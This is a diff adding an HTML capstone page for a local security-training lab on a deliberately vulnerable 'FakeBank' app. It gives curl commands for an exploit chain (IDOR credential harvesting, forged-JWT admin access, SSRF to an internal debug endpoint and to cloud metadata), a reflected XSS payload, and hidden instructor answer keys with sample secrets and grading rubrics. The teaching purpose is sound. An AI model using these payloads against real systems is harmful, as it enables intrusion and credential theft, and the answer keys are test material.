@@ -1,0 +1,109 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8"><meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Lab 8 · Capstone · Level 6 · FakeBank</title>
+  <link rel="stylesheet" href="/lab6.css">
+</head>
+<body>
+  <header><nav class="navbar"><div class="container">
+    <div class="logo"><h1>🏦 FakeBank · Level 6</h1></div>
+    <ul class="nav-links">
+      <li><a href="/lab6">All L6 Labs</a></li>
+      <li><a href="/lab">Recon Lab</a></li>
+      <li><button class="toggle-btn" id="mode">👁 Student</button></li>
+    </ul>
+  </div></nav></header>
+
+  <section class="lab-head tt-cap">
+    <div class="container">
+      <a class="backlink" href="/lab6">← All Level 6 labs</a>
+      <h1>🏁 Lab 8 — Capstone Engagement</h1>
+      <p class="lead">Put it all together. Run a full assessment of FakeBank end to end — scope, discover, correlate
+      static and dynamic findings, chain a real exploit path, then write a professional report. This is the exam:
+      the deliverable is a report a client would pay for.</p>
+      <div class="tags"><span class="owasp-tag">PTES / Reporting</span><span class="pill">Tools: all of the above</span><span class="pill">~90 min</span><span class="pill">5 tasks</span></div>
+    </div>
+  </section>
+
+  <main><div class="container">
+
+    <div class="legalbox"><strong>⚠️ Scope.</strong> The entire engagement stays on your own machine
+    (<code>127.0.0.1:3000</code>). Treat this as an authorised test with the lab as the signed scope — write your
+    Rules of Engagement in Task 8.1 as if it were real.</div>
+
+    <div class="task-card accent-cap">
+      <div class="task-head"><span class="task-num">LAB 8.1</span><span class="difficulty diff-beginner">Beginner</span><h4>Scope &amp; attack surface</h4></div>
+      <p>State the Rules of Engagement (target, hours, what's out of scope) and enumerate the app's surface. Pull the app's own OWASP map as a starting inventory:</p>
+      <div class="code-block">curl -s http://localhost:3000/api/v1/owasp-map | python3 -m json.tool
+curl -s http://localhost:3000/robots.txt</div>
+      <div class="deliver"><span class="lbl">Deliverable</span>A one-paragraph RoE + an inventory table of endpoints/assets and the OWASP category each maps to.</div>
+      <details class="ins"><summary>Instructor — answer</summary>RoE: target <code>127.0.0.1:3000</code>, black-/grey-box, no DoS, data may be reset. Inventory should include the <code>/api/v1/*</code> endpoints, the hidden paths (<code>/.git/config</code>, <code>/api/v1/debug</code>, <code>/backup</code>, <code>/admin-secret-panel-2024</code>) and the OWASP A01/A02/A03/A06/A10 categories. Marks for structure, not exhaustiveness.</details>
+    </div>
+
+    <div class="task-card accent-cap">
+      <div class="task-head"><span class="task-num">LAB 8.2</span><span class="difficulty diff-intermediate">Intermediate</span><h4>Static + composition sweep</h4></div>
+      <p>Run the code and dependency scanners from Labs 1 &amp; 3 and correlate their output into one candidate list.</p>
+      <div class="code-block">semgrep scan --config p/javascript --config p/secrets --config labs/sast/fakebank-rules.yaml server.js
+syft dir:. -o table
+osv-scanner --lockfile package-lock.json</div>
+      <div class="deliver"><span class="lbl">Deliverable</span>A correlated candidate-findings table (source · file:line/package · severity) — code findings from Semgrep and any dependency findings, de-duplicated.</div>
+      <details class="ins"><summary>Instructor — answer</summary>Expected code candidates: hardcoded JWT secret (:113), AES key (:730), reflected XSS (:493/513/544), weak hashes (:716/717), and the custom-rule hits (hardcoded passwords, alg:none, IDOR). Deps: clean as-is (the point — SCA is about future/frozen risk). Marks for correlating and prioritising, not raw count.</details>
+    </div>
+
+    <div class="task-card accent-cap">
+      <div class="task-head"><span class="task-num">LAB 8.3</span><span class="difficulty diff-advanced">Advanced</span><h4>Exploit chain — nobody → admin → internal → cloud</h4></div>
+      <p>Chain the individual labs into one attacker narrative and capture the evidence at each hop:</p>
+      <div class="code-block"># 1) harvest every credential (IDOR)
+curl -s http://localhost:3000/api/v1/users
+# 2) become admin with a forged token (no secret needed)
+curl -s -o /dev/null -w "%{http_code}\n" -H "Authorization: fake-jwt-1-x" http://localhost:3000/admin-secret-panel-2024
+# 3) SSRF to the internal secret store
+curl -s -X POST -H 'Content-Type: application/json' -d '{"url":"http://127.0.0.1:3000/api/v1/debug"}' http://localhost:3000/api/v1/fetch-url
+# 4) SSRF to cloud metadata
+curl -s -X POST -H 'Content-Type: application/json' -d '{"url":"http://169.254.169.254/latest/meta-data"}' http://localhost:3000/api/v1/fetch-url</div>
+      <div class="deliver"><span class="lbl">Deliverable</span>A numbered kill-chain: each step's command, the evidence it returned, and the access it granted — ending at full compromise.</div>
+      <details class="ins"><summary>Instructor — verified chain</summary>
+        (1) <code>/api/v1/users</code> → 7 accounts incl. passwords + MFA. (2) <code>fake-jwt-1-x</code> → admin panel <b>200</b> (also alg:none). (3) debug via SSRF → <code>jwt_secret: super-secret-jwt-key-12345</code>, <code>db_password: SecurePass123</code>. (4) metadata via SSRF → <code>AccessKeyId: AKIAIOSFODNN7EXAMPLE</code>. Narrative: unauthenticated → full admin → internal secrets → cloud credentials.</details>
+    </div>
+
+    <div class="task-card accent-cap">
+      <div class="task-head"><span class="task-num">LAB 8.4</span><span class="difficulty diff-intermediate">Intermediate</span><h4>Dynamic confirmation</h4></div>
+      <p>Confirm one code-level finding dynamically to show the SAST→DAST/IAST bridge — the reflected XSS is ideal.</p>
+      <div class="code-block">curl -s "http://localhost:3000/api/v1/render-search?q=&lt;script&gt;alert(document.domain)&lt;/script&gt;"
+# (optional) run with the IAST agent attached to capture the in-process trace</div>
+      <div class="deliver"><span class="lbl">Deliverable</span>The unescaped reflection (and, if used, the IAST agent log) proving the finding is exploitable, not theoretical.</div>
+      <details class="ins"><summary>Instructor — verified</summary>Response reflects <code>&lt;script&gt;…&lt;/script&gt;</code> unescaped (<code>server.js:515</code>); the IAST agent prints the <code>req.query.q → res.send</code> finding. Ties three techniques to one bug.</details>
+    </div>
+
+    <div class="task-card accent-cap">
+      <div class="task-head"><span class="task-num">LAB 8.5</span><span class="difficulty diff-advanced">Advanced</span><h4>The report</h4></div>
+      <p>Write a professional penetration-test report: an executive summary (business risk, no jargon), a findings
+      table, and a full finding-loop for your <b>top five</b> issues (reproduce · CWE · CVSS vector+score · impact ·
+      remediation · retest). Use the app's template at <a href="/lab/report">/lab/report</a> as a skeleton.</p>
+      <div class="deliver"><span class="lbl">Deliverable</span>A <code>report.md</code> — exec summary + findings table + 5 finding-loops + a remediation roadmap.</div>
+      <details class="ins"><summary>Instructor — rubric &amp; expected top 5</summary>
+        <table><tr><th>Finding</th><th>CWE</th><th>CVSS</th></tr>
+        <tr><td>JWT auth bypass (alg:none / fake-jwt)</td><td>287/347</td><td><span class="score">9.8 Critical</span></td></tr>
+        <tr><td>Predictable reset token echoed in response</td><td>640</td><td><span class="score">9.1 Critical</span></td></tr>
+        <tr><td>SSRF → internal secrets / cloud creds</td><td>918</td><td><span class="score">8.6 High</span></td></tr>
+        <tr><td>Unauthenticated IDOR / data exposure</td><td>639</td><td><span class="score">7.5 High</span></td></tr>
+        <tr><td>Reflected XSS</td><td>79</td><td><span class="score">6.1 Medium</span></td></tr></table>
+        Marking (100): exec summary 15 · findings table 15 · 5 finding-loops 50 (10 each, real CVSS vectors required) ·
+        remediation roadmap 15 · professionalism 5. Deduct for scoring by vibes instead of a vector, or missing retest steps.</details>
+    </div>
+
+    <div class="lesson"><b>You're done.</b> You've taken FakeBank from source code to a full compromise and back to a
+    remediation plan — using SAST, SCA, DAST, IAST, fuzzing, SSRF, and access-control testing exactly as a real
+    application-security engagement does.</div>
+
+    <div class="pager"><a href="/lab6/iast">← IAST</a><a href="/lab6">Back to all labs</a></div>
+  </div></main>
+
+  <footer><div class="container">
+    <p>&copy; 2026 FakeBank — Level 6. Educational use on your own local copy only.</p>
+    <p class="disclaimer">⚠️ Answer keys are hidden in Student view. Never test systems you don't own.</p>
+  </div></footer>
+  <script src="/lab6.js"></script>
+</body>
+</html>
